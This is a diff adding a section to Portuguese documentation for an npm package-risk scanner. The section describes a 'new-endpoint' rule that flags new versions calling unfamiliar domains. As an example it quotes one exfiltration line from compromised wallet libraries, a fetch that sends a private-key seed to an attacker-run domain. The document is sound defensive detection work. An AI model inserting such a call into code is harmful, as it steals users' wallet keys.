@@ -345,6 +345,14 @@ O padrão do **Shai-Hulud** (2025): com o token do npm de quem instalou, o malwa
 
 O diff é por pacote, não por arquivo: um comportamento que o pacote já tinha em algum arquivo não pontua de novo quando aparece em outro.
 
+### `new-endpoint`
+**40 pontos.** A versão nova passou a mandar requisições para um domínio que a anterior não chamava. Conta o endereço escrito no próprio código e passado direto a uma chamada de rede (`fetch`, `axios.post`, `https.request`, `got`, `new WebSocket`, `xhr.open`, `sendBeacon`), ou numa constante do topo do arquivo. Um subdomínio novo de um domínio que já era chamado não conta (`api.x.com` e `cdn.x.com` são o mesmo `x.com`), nem `localhost`, a rede local e `example.com`.
+
+- **Exemplo:** o `xrpl` 4.2.1 (2025) e o `@solana/web3.js` 1.95.7 (2024), duas bibliotecas de carteira que já usavam rede, ganharam um `fetch("https://0x9c.xyz/xc", { headers: { "ad-referral": seed } })`, que mandava a chave privada para um domínio criado dias antes. Era a única mudança: sem este sinal, as duas davam BAIXO. Com ele, MÉDIO; contando a idade da versão (`recent-release`), ALTO.
+- **Legítimo quando:** a biblioteca passou a falar com um serviço novo do próprio projeto (o `prisma` 7 chama `prisma-generate-server.prisma.workers.dev`) ou trocou de domínio. Nos pacotes legítimos medidos, aconteceu em 1 de 451 atualizações de major e em nenhuma de 2.122 atualizações dentro da major.
+- **O que fazer:** veja o domínio no motivo e procure a chamada no diff. Desconfie de domínio recém-registrado, sem relação com o projeto, e do que vai junto na requisição (chave, semente, token, variáveis de ambiente).
+- **Não pega:** endereço montado em tempo de execução ou guardado longe da chamada, e um domínio que a versão anterior já chamava.
+
 ### `new-bin-behavior`
 **10 pontos.** A versão nova passou a usar `child_process` ou rede, mas **só no executável de linha de comando** (`bin`) de um pacote que também é biblioteca. Substitui o `new-child_process`/`new-network` de 30 pontos.
 
